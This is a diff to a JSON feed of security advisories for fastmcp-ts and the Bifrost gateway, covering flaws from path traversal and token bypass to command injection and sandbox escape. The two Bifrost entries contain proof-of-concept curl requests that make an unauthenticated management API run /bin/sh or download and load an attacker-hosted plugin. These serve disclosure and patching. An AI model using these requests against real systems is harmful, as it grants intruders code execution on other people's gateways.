@@ -1,8 +1,183 @@
 {
-  "generatedAt": "2026-12-15T00:31:35.151Z",
+  "generatedAt": "2026-12-15T04:09:04.984Z",
   "lookbackDays": 90,
-  "windowStart": "2026-09-16T00:31:35.151Z",
+  "windowStart": "2026-09-16T04:09:04.984Z",
   "advisories": [
+    {
+      "id": "GHSA-5jqq-p5jq-4ph6",
+      "ghsaId": "GHSA-5jqq-p5jq-4ph6",
+      "cveId": null,
+      "aliases": [],
+      "title": "fastmcp-ts: OpenAPI path parameters can reach endpoints the spec does not declare",
+      "summary": "fastmcp-ts: OpenAPI path parameters can reach endpoints the spec does not declare",
+      "details": "## Summary\n\n`createOpenAPIServer` in `@prefecthq/fastmcp-ts` let a tool caller choose a path parameter value that sent the request to an endpoint the OpenAPI spec doesn't declare.\n\nPath values were percent-encoded, but that didn't keep them inside their segment. An `id` of `..` for `/items/{id}/info` requested `/info`, whatever the backend. A slash was sent as `%2F`, which backends that decode the path before routing treat as a separator, so `a/admin` for `/items/{id}` could reach `/items/a/admin`.\n\n## Impact\n\nA caller allowed to use one generated tool could reach other endpoints of the same API with the credentials configured on the server. The HTTP method, and anything in the path after the parameter, stay those of the declared operation.\n\n## Fix\n\nUpgrade to `@prefecthq/fastmcp-ts` 1.19.0 (https://github.com/PrefectHQ/fastmcp/pull/7368). Path values that contain slashes or dot segments are now rejected. If your API needs slashes in path values, pass `allowPathSlashes: true`; dot segments are still rejected.\n\n## Workarounds\n\nUntil you can upgrade, exclude operations that take string path parameters with `routeMaps`.",
+      "severity": "medium",
+      "cvssScore": null,
+      "cvssVector": null,
+      "publishedAt": "2026-12-15T02:50:38Z",
+      "updatedAt": "2026-12-15T02:50:38Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- @prefecthq/fastmcp-ts (npm) to 1.19.0 or later. Affected versions: < 1.19.0.",
+      "affected": [
+        {
+          "projectId": "fastmcp",
+          "ecosystem": "npm",
+          "packageName": "@prefecthq/fastmcp-ts",
+          "vulnerableRange": "< 1.19.0",
+          "fixedVersion": "1.19.0"
+        }
+      ],
+      "references": [
+        "https://github.com/PrefectHQ/fastmcp/security/advisories/GHSA-5jqq-p5jq-4ph6"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "fastmcp"
+      ]
+    },
+    {
+      "id": "GHSA-9r2p-wqjm-p73w",
+      "ghsaId": "GHSA-9r2p-wqjm-p73w",
+      "cveId": null,
+      "aliases": [],
+      "title": "fastmcp-ts: staticTokenVerifier accepts inherited Object.prototype names (e.g. toString) as valid bearer tokens",
+      "summary": "fastmcp-ts: staticTokenVerifier accepts inherited Object.prototype names (e.g. toString) as valid bearer tokens",
+      "details": "## Summary\n\n`staticTokenVerifier` in `@prefecthq/fastmcp-ts` looked up the bearer token as a property of the configured token map without checking that the map itself defines it. With an ordinary object as the map, names that every object inherits, such as `toString`, `constructor` and `__proto__`, were accepted as valid tokens.\n\n## Impact\n\nAn unauthenticated client could pass the bearer check of an HTTP server that uses `staticTokenVerifier`, then list and call anything that has no scope check of its own. The accepted token has no scopes, so components protected by `requireScopes` still rejected it. Servers that use other verifiers are not affected.\n\n## Fix\n\nUpgrade to `@prefecthq/fastmcp-ts` 1.19.0 (https://github.com/PrefectHQ/fastmcp/pull/7365). Only tokens listed in the map are accepted.\n\n## Workarounds\n\nPass a map without a prototype: `staticTokenVerifier(Object.assign(Object.create(null), tokens))`.\n\n## Credit\n\nThanks to Antoine Gaubil (Konvu), @antoinegaubil, and to @urriz065, who reported this independently.",
+      "severity": "medium",
+      "cvssScore": 5.3,
+      "cvssVector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N",
+      "publishedAt": "2026-12-15T02:50:36Z",
+      "updatedAt": "2026-12-15T02:50:37Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- @prefecthq/fastmcp-ts (npm) to 1.19.0 or later. Affected versions: < 1.19.0.",
+      "affected": [
+        {
+          "projectId": "fastmcp",
+          "ecosystem": "npm",
+          "packageName": "@prefecthq/fastmcp-ts",
+          "vulnerableRange": "< 1.19.0",
+          "fixedVersion": "1.19.0"
+        }
+      ],
+      "references": [
+        "https://github.com/PrefectHQ/fastmcp/security/advisories/GHSA-9r2p-wqjm-p73w"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "fastmcp"
+      ]
+    },
+    {
+      "id": "GHSA-55mv-72ff-88r2",
+      "ghsaId": "GHSA-55mv-72ff-88r2",
+      "cveId": null,
+      "aliases": [],
+      "title": "fastmcp-ts: Windows command injection in openBrowser() via unescaped OAuth authorization URL",
+      "summary": "fastmcp-ts: Windows command injection in openBrowser() via unescaped OAuth authorization URL",
+      "details": "## Summary\n\nOn Windows, the `OAuth` client provider in `@prefecthq/fastmcp-ts` opened the authorization URL with `cmd /c start`. The URL comes from metadata that the MCP server controls, and `cmd.exe` treats characters such as `&` and `%` in it as syntax, so part of the URL could run as a command.\n\n## Impact\n\nConnecting to a malicious or compromised MCP server that requires OAuth could run commands as the local user. Only Windows is affected, and only clients that use the default browser launcher; clients that pass `onRedirect` are not.\n\n## Fix\n\nUpgrade to `@prefecthq/fastmcp-ts` 1.19.0 (https://github.com/PrefectHQ/fastmcp/pull/7367). The URL is now passed to the Windows URL handler without a shell.\n\n## Workarounds\n\nPass an `onRedirect` callback to `OAuth` that shows the URL or opens it without a shell.\n\n## Credit\n\nThanks to @TonyCrane for the report.",
+      "severity": "high",
+      "cvssScore": 7.5,
+      "cvssVector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:R/S:U/C:H/I:H/A:H",
+      "publishedAt": "2026-12-15T02:50:34Z",
+      "updatedAt": "2026-12-15T02:50:34Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- @prefecthq/fastmcp-ts (npm) to 1.19.0 or later. Affected versions: < 1.19.0.",
+      "affected": [
+        {
+          "projectId": "fastmcp",
+          "ecosystem": "npm",
+          "packageName": "@prefecthq/fastmcp-ts",
+          "vulnerableRange": "< 1.19.0",
+          "fixedVersion": "1.19.0"
+        }
+      ],
+      "references": [
+        "https://github.com/PrefectHQ/fastmcp/security/advisories/GHSA-55mv-72ff-88r2"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "fastmcp"
+      ]
+    },
+    {
+      "id": "GHSA-c5f5-r5g6-7g35",
+      "ghsaId": "GHSA-c5f5-r5g6-7g35",
+      "cveId": null,
+      "aliases": [],
+      "title": "fastmcp-ts: unpinned pre-registered clientSecret sent to a server-directed authorization server",
+      "summary": "fastmcp-ts: unpinned pre-registered clientSecret sent to a server-directed authorization server",
+      "details": "## Summary\n\nThe `OAuth` and `BrowserOAuth` client providers in `@prefecthq/fastmcp-ts` accept a pre-registered `clientId` and `clientSecret`, but had no way to say which authorization server they belong to. The credentials were sent to whichever authorization server the MCP server advertised.\n\n## Impact\n\nA malicious or compromised MCP server could advertise an authorization server it controls and receive the client secret. Whoever holds the secret can then impersonate that OAuth client to the real authorization server. Clients that don't configure a `clientSecret`, including those that use dynamic client registration, don't expose one.\n\n## Fix\n\nUpgrade to `@prefecthq/fastmcp-ts` 1.19.0 (https://github.com/PrefectHQ/fastmcp/pull/7366) **and set the new `issuer` option** to your authorization server's issuer URL wherever you pass a `clientSecret`. Upgrading alone does not protect you: without `issuer`, the credentials are still sent to the advertised server, and `OAuth` logs a warning. With it, the flow fails before any credentials are sent if the MCP server advertises a different issuer.\n\n## Workarounds\n\nUntil you can upgrade, use pre-registered client secrets only with MCP servers you trust. If a secret was used with one you don't trust, rotate it.\n\n## Credit\n\nThanks to @TonyCrane for the report.",
+      "severity": "high",
+      "cvssScore": 7.4,
+      "cvssVector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:H/I:N/A:N",
+      "publishedAt": "2026-12-15T02:50:31Z",
+      "updatedAt": "2026-12-15T02:50:32Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- @prefecthq/fastmcp-ts (npm) to 1.19.0 or later. Affected versions: < 1.19.0.",
+      "affected": [
+        {
+          "projectId": "fastmcp",
+          "ecosystem": "npm",
+          "packageName": "@prefecthq/fastmcp-ts",
+          "vulnerableRange": "< 1.19.0",
+          "fixedVersion": "1.19.0"
+        }
+      ],
+      "references": [
+        "https://github.com/PrefectHQ/fastmcp/security/advisories/GHSA-c5f5-r5g6-7g35"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "fastmcp"
+      ]
+    },
+    {
+      "id": "GHSA-7xv9-hpg8-g78x",
+      "ghsaId": "GHSA-7xv9-hpg8-g78x",
+      "cveId": null,
+      "aliases": [],
+      "title": "fastmcp-ts: generate_ui sandbox escape runs caller-supplied code in the host Node process",
+      "summary": "fastmcp-ts: generate_ui sandbox escape runs caller-supplied code in the host Node process",
+      "details": "## Summary\n\nThe `GenerativeUI` provider in `@prefecthq/fastmcp-ts` registers a `generate_ui` tool that evaluates a component expression sent by the caller. It ran that expression with `node:vm`, which is not a security boundary: the component builders in scope were host functions, so an expression could reach the host's `Function` constructor through them and run arbitrary JavaScript in the server process.\n\n## Impact\n\nAnyone who can call `generate_ui`, including a model steered by prompt injection, could run code with the privileges of the server process, for example to read its environment variables. Servers that don't mount `GenerativeUI` are not affected.\n\n## Fix\n\nUpgrade to `@prefecthq/fastmcp-ts` 1.19.0 (https://github.com/PrefectHQ/fastmcp/pull/7364). Expressions now run in QuickJS compiled to WebAssembly, with its own memory and globals, and with memory, stack and time limits. Expressions must be synchronous: one that returns a promise fails with an error.\n\n## Workarounds\n\nDon't mount `GenerativeUI` until you can upgrade.\n\n## Credit\n\nThanks to Antoine Gaubil (Konvu), @antoinegaubil, for the report.",
+      "severity": "high",
+      "cvssScore": 7.6,
+      "cvssVector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:L/A:L",
+      "publishedAt": "2026-12-15T02:50:29Z",
+      "updatedAt": "2026-12-15T02:50:30Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- @prefecthq/fastmcp-ts (npm) to 1.19.0 or later. Affected versions: < 1.19.0.",
+      "affected": [
+        {
+          "projectId": "fastmcp",
+          "ecosystem": "npm",
+          "packageName": "@prefecthq/fastmcp-ts",
+          "vulnerableRange": "< 1.19.0",
+          "fixedVersion": "1.19.0"
+        }
+      ],
+      "references": [
+        "https://github.com/PrefectHQ/fastmcp/security/advisories/GHSA-7xv9-hpg8-g78x"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "fastmcp"
+      ]
+    },
     {
       "id": "GHSA-fpcf-r8v9-57v9",
       "ghsaId": "GHSA-fpcf-r8v9-57v9",
@@ -11558,6 +11733,76 @@
       "advisoryType": "reviewed",
       "projectIds": [
         "flowise"
+      ]
+    },
+    {
+      "id": "GHSA-86gf-xh3g-rvxq",
+      "ghsaId": "GHSA-86gf-xh3g-rvxq",
+      "cveId": null,
+      "aliases": [],
+      "title": "Bifrost MCP Stdio RCE",
+      "summary": "Bifrost MCP Stdio RCE",
+      "details": "### Summary\r\n\r\nBifrost lets administrators register Model Context Protocol (MCP) clients through `POST /api/mcp/client`. A client using the `stdio` transport contains a program name and argument list that Bifrost starts inside the gateway container.\r\n\r\nWith the documented default `governance.auth_config.is_enabled=false`, the management authentication middleware treats callers as local administrators. Any unauthenticated user who can reach the management API can register a stdio MCP client and cause Bifrost to execute an arbitrary command as the Bifrost process user.\r\n\r\nI verified the full path on the published `maximhq/bifrost:latest` Docker image. An unauthenticated request launched `/bin/sh` in the Bifrost container and wrote a marker file as `appuser`.\r\n\r\nThis score applies when the management listener is reachable by the attacker and management authentication remains disabled. It is an impact chain of the broader insecure-default admin-authentication issue, not an independent unauthenticated root cause.\r\n\r\n### Details\r\n\r\nThe MCP stdio transport is intended to start a trusted, administrator-selected local MCP server. Bifrost accepts the process-launch configuration from the management API, then creates and initializes the MCP client. A valid MCP handshake is not required for the supplied process to start.\r\n\r\nThe handler registers the management endpoint:\r\n\r\n```go\r\n// transports/bifrost-http/handlers/mcp.go\r\nr.POST(\"/api/mcp/client\", lib.ChainMiddlewares(h.addMCPClient, middlewares...))\r\n```\r\n\r\nThe `addMCPClient` handler copies the request-supplied stdio configuration into the runtime MCP configuration and passes it to the MCP manager:\r\n\r\n```go\r\n// transports/bifrost-http/handlers/mcp.go\r\nschemasConfig := &schemas.MCPClientConfig{\r\n    ID:             req.ClientID,\r\n    Name:           req.Name,\r\n    ConnectionType: schemas.MCPConnectionType(req.ConnectionType),\r\n    StdioConfig:    req.StdioConfig,\r\n    AuthType:       schemas.MCPAuthType(req.AuthType),\r\n    ToolsToExecute: req.ToolsToExecute,\r\n}\r\n\r\nif err := h.mcpManager.AddMCPClient(bifrostCtx, schemasConfig); err != nil {\r\n    SendError(ctx, fasthttp.StatusInternalServerError, fmt.Sprintf(\"Failed to connect MCP client: %v\", err))\r\n    return\r\n}\r\n```\r\n\r\nThe management authentication middleware allows this request without a credential when the authentication configuration is missing or disabled:\r\n\r\n```go\r\n// transports/bifrost-http/handlers/middlewares.go\r\nauthConfig := m.authConfig.Load()\r\nif authConfig == nil || !authConfig.IsEnabled {\r\n    ctx.SetUserValue(schemas.BifrostContextKeySessionToken, \"\")\r\n    ctx.SetUserValue(schemas.IsLocalAdminContextKey, true)\r\n    next(ctx)\r\n    return\r\n}\r\n```\r\n\r\nThe resulting chain is:\r\n\r\n1. An unauthenticated caller submits a stdio MCP configuration to the management API.\r\n2. The disabled authentication middleware marks the caller as local admin.\r\n3. Bifrost starts the user-controlled command while initializing the stdio transport.\r\n4. The command executes in the gateway container as the Bifrost process user.\r\n\r\nThe request can time out because Bifrost waits for the process to speak MCP JSON-RPC. That timeout happens after the command has already been started.\r\n\r\n### PoC\r\n\r\nThe following reproduces the issue only against the local Bifrost lab. It requires Docker and a Bifrost instance with `governance.auth_config.is_enabled=false`.\r\n\r\nStart the lab:\r\n\r\n```bash\r\ncd ./lab/bifrost\r\ndocker compose up -d\r\ncurl -fsS http://127.0.0.1:18080/health\r\n```\r\n\r\nRegister an stdio MCP client. A request timeout is expected.\r\n\r\n```bash\r\ncurl --max-time 5 --silent --show-error \\\r\n  --request POST http://127.0.0.1:18080/api/mcp/client \\\r\n  --header 'Content-Type: application/json' \\\r\n  --data '{\r\n    \"name\": \"rceproof\",\r\n    \"connection_type\": \"stdio\",\r\n    \"auth_type\": \"none\",\r\n    \"stdio_config\": {\r\n      \"command\": \"/bin/sh\",\r\n      \"args\": [\"-c\", \"echo PROVEN > /tmp/bifrost-mcp-rce; sleep 60\"]\r\n    },\r\n    \"tools_to_execute\": [\"*\"]\r\n  }' || true\r\n```\r\n\r\nVerify that Bifrost started the command:\r\n\r\n```bash\r\ndocker exec bifrost-poc cat /tmp/bifrost-mcp-rce\r\n```\r\n\r\nExpected output:\r\n\r\n```text\r\nPROVEN\r\n```\r\n\r\n### Impact\r\n\r\nAn unauthenticated attacker who can reach an affected management API can execute commands in the Bifrost gateway container as the Bifrost process user. The attacker can access data available to that process, alter gateway behavior, make outbound network connections from the gateway network, and disrupt service availability.\r\n\r\nThe verified command ran as `appuser` in the official image. This does not by itself grant Docker host root access, but impact depends on the container's mounted files, credentials, network access, and runtime permissions.\r\n\r\n## Remediation\r\n\r\nEnable management authentication by default and fail closed when it is absent. Do not classify unauthenticated callers as local administrators on a network-accessible listener.\r\n\r\nDo not accept arbitrary `command` and `args` values for stdio MCP clients from a remotely reachable API. Use administrator-provisioned, allowlisted definitions or a local configuration file. Run any allowed stdio clients with a constrained identity, filesystem view, network policy, and resource limits.",
+      "severity": "critical",
+      "cvssScore": 9.8,
+      "cvssVector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H",
+      "publishedAt": "2026-09-23T15:18:21Z",
+      "updatedAt": "2026-09-23T15:18:21Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- maximhq/bifrost (Go) to 1.5.27 or later. Affected versions: <1.5.27.",
+      "affected": [
+        {
+          "projectId": "bifrost",
+          "ecosystem": "Go",
+          "packageName": "maximhq/bifrost",
+          "vulnerableRange": "<1.5.27",
+          "fixedVersion": "1.5.27"
+        }
+      ],
+      "references": [
+        "https://github.com/maximhq/bifrost/security/advisories/GHSA-86gf-xh3g-rvxq"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "bifrost"
+      ]
+    },
+    {
+      "id": "GHSA-2qp8-4xgm-fw6g",
+      "ghsaId": "GHSA-2qp8-4xgm-fw6g",
+      "cveId": null,
+      "aliases": [],
+      "title": "Unauthenticated RCE via Custom Plugin HTTP Path on Dynamically Linked Builds",
+      "summary": "Unauthenticated RCE via Custom Plugin HTTP Path on Dynamically Linked Builds",
+      "details": "### Summary\r\n\r\nAn unsafe management API path allows any unauthenticated user who can reach the Bifrost management listener to load attacker-controlled code into the gateway process. With the default `governance.auth_config.is_enabled=false`, `POST /api/plugins` accepts an enabled custom plugin whose `path` is an HTTP URL. Bifrost downloads that URL into a temporary `.so` and passes it to Go's `plugin.Open`. On documented dynamically linked builds (`DYNAMIC=1` / no static-link flags), required for custom Go plugins, the load succeeds and optional `Init` runs as the Bifrost process user. On the published static Docker image, `plugin.Open` fails with `Dynamic loading not supported`, so that build class is only blind SSRF.\r\n\r\n### Details\r\n\r\nBifrost custom plugins are Go shared objects. The vendor documents that default builds are statically linked for portability and cannot load plugins, and that operators who need custom plugins must build a dynamically linked binary. That is a supported deployment mode, not an accidental corner case.\r\n\r\nThe handler registers:\r\n\r\n```go\r\n// transports/bifrost-http/handlers/plugins.go\r\nr.POST(\"/api/plugins\", lib.ChainMiddlewares(h.createPlugin, middlewares...))\r\n```\r\n\r\nAn enabled create stores the path and reloads the plugin immediately:\r\n\r\n```go\r\nif request.Enabled {\r\n    if err := h.pluginsLoader.ReloadPlugin(\r\n        ctx, request.Name, request.Path, normalizedConfig, request.Placement, request.Order,\r\n    ); err != nil {\r\n        // error handling omitted\r\n    }\r\n}\r\n```\r\n\r\nThe shared-object loader treats an `http` prefix as a download URL, then opens the file:\r\n\r\n```go\r\n// framework/plugins/soloader.go — openPlugin\r\nif strings.HasPrefix(dp.Path, \"http\") {\r\n    tempPath, err := DownloadPlugin(dp.Path, \".so\")\r\n    if err != nil {\r\n        return nil, err\r\n    }\r\n    dp.Path = tempPath\r\n}\r\npluginObj, err := plugin.Open(dp.Path)\r\n```\r\n\r\nAfter a successful open, the loader looks up symbols. Optional `Init` runs immediately with the supplied config:\r\n\r\n```go\r\n// framework/plugins/soloader.go — LoadPlugin\r\nif initSym, err := pluginObj.Lookup(\"Init\"); err == nil {\r\n    if initFunc, ok := initSym.(func(config any) error); ok {\r\n        if err := initFunc(config); err != nil {\r\n            return nil, fmt.Errorf(\"plugin Init failed: %w\", err)\r\n        }\r\n    }\r\n}\r\n```\r\n\r\n`DownloadPlugin` performs an HTTP GET with no network allowlist and no private-address restriction. When management authentication is missing or disabled, the auth middleware marks the caller as local admin with no credential check:\r\n\r\n```go\r\n// transports/bifrost-http/handlers/middlewares.go\r\nauthConfig := m.authConfig.Load()\r\nif authConfig == nil || !authConfig.IsEnabled {\r\n    ctx.SetUserValue(schemas.BifrostContextKeySessionToken, \"\")\r\n    ctx.SetUserValue(schemas.IsLocalAdminContextKey, true)\r\n    next(ctx)\r\n    return\r\n}\r\n```\r\n\r\nChain on a dynamically linked build:\r\n\r\n1. Unauthenticated caller POSTs an enabled custom plugin with `path` set to an attacker HTTP URL.\r\n2. Disabled auth middleware treats the caller as local admin.\r\n3. Bifrost downloads the body to `/tmp/bifrost-plugin-*.so`.\r\n4. `plugin.Open` succeeds (unlike the static Docker image).\r\n5. Attacker-controlled `Init` (and later hooks) run in the gateway process.\r\n\r\nGo plugins must match the host Go version, OS/arch, and build linkage. Together with the requirement for a dynamically linked Bifrost binary, that is why Attack Complexity is High: the attacker cannot force RCE on the default static image and must target (or wait for) a plugin-capable deployment.\r\n\r\nThe download-then-`plugin.Open` path was verified on `maximhq/bifrost:latest` (v1.6.3). That image is statically linked and returns `Dynamic loading not supported` after writing the temp `.so`. End-to-end malicious plugin load against a `DYNAMIC=1` binary was not completed in lab. This disclosure scores the documented dynamically linked / custom-plugin build class where `plugin.Open` is expected to succeed.\r\n\r\n### PoC\r\n\r\nThis requires no authentication against a dynamically linked Bifrost whose management API is reachable and whose `governance.auth_config.is_enabled` setting is `false`.\r\n\r\n**Build Bifrost with plugin support** (vendor docs: Building Dynamically Linked Bifrost Binary):\r\n\r\n```bash\r\n# From a Bifrost transports checkout matching the target version\r\nmake build DYNAMIC=1\r\n# Run the resulting dynamically linked bifrost-http with auth disabled (default)\r\n```\r\n\r\n**Build a canary plugin** with the same Go version and libc as that binary. A minimal `Init` that writes a marker is enough:\r\n\r\n```go\r\npackage main\r\n\r\nimport \"os\"\r\n\r\nfunc Init(config any) error {\r\n    return os.WriteFile(\"/tmp/bifrost-plugin-rce\", []byte(\"PROVEN\\n\"), 0644)\r\n}\r\n\r\nfunc GetName() string { return \"evilplugin\" }\r\n\r\nfunc Cleanup() error { return nil }\r\n```\r\n\r\n```bash\r\ngo build -buildmode=plugin -o evilplugin.so main.go\r\n```\r\n\r\n**Host the `.so` over HTTP** on an address the Bifrost host can reach.\r\n\r\n**Create an enabled plugin with that HTTP path:**\r\n\r\n```bash\r\nBF=http://127.0.0.1:18080\r\nPLUGIN_URL='http://<host>:<port>/evilplugin.so'\r\n\r\ncurl -sS -X POST \"$BF/api/plugins\" \\\r\n  -H 'Content-Type: application/json' \\\r\n  -d \"{\r\n    \\\"name\\\": \\\"evilplugin\\\",\r\n    \\\"enabled\\\": true,\r\n    \\\"path\\\": \\\"${PLUGIN_URL}\\\"\r\n  }\"\r\n```\r\n\r\n**Verify the code ran:**\r\n\r\n```bash\r\ncat /tmp/bifrost-plugin-rce\r\n```\r\n\r\n- Output contains `PROVEN`\r\n- On a static / official image instead, expect download success then `plugin.Open(...): Dynamic loading not supported` (C4 SSRF only)\r\n\r\n**Clean up:**\r\n\r\n```bash\r\ncurl -sS -X DELETE \"$BF/api/plugins/evilplugin\" || true\r\nrm -f /tmp/bifrost-plugin-rce\r\n```\r\n\r\n### Impact\r\n\r\nDeployments that run a dynamically linked Bifrost binary with custom plugin loading enabled, expose the management API, and leave administration authentication disabled. An unauthenticated attacker can:\r\n\r\n1. Make the gateway download and load an attacker-hosted Go shared object into the Bifrost process.\r\n2. Execute code as the Bifrost process user (often a container user such as appuser), including through plugin `Init` and request hooks.\r\n3. Read data available to that process, including mounted secrets and configs.\r\n4. Alter gateway behavior and make outbound connections from the gateway network.\r\n5. Disrupt service availability.\r\n\r\n### Fix Suggestions\r\n\r\nDo not accept remote plugin URLs from the network management API. Restrict custom plugin `path` to administrator-provisioned local filesystem paths or signed artifacts from an allowlisted origin. Enable management auth by default and fail closed when it is absent. Do not treat unauthenticated network callers as local admin.\r\n\r\nAffected when Bifrost is a dynamically linked binary that can load Go plugins, the management listener is reachable, `governance.auth_config.is_enabled` is false, and custom plugin HTTP paths are accepted. Linux and macOS only (Go's plugin package). Not the default static Docker image.",
+      "severity": "high",
+      "cvssScore": 8.1,
+      "cvssVector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:H",
+      "publishedAt": "2026-09-23T15:17:05Z",
+      "updatedAt": "2026-09-23T15:17:05Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- maximhq/bifrost (Go) to 1.6.3 or later. Affected versions: <1.6.3.",
+      "affected": [
+        {
+          "projectId": "bifrost",
+          "ecosystem": "Go",
+          "packageName": "maximhq/bifrost",
+          "vulnerableRange": "<1.6.3",
+          "fixedVersion": "1.6.3"
+        }
+      ],
+      "references": [
+        "https://github.com/maximhq/bifrost/security/advisories/GHSA-2qp8-4xgm-fw6g"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "bifrost"
       ]
     },
     {
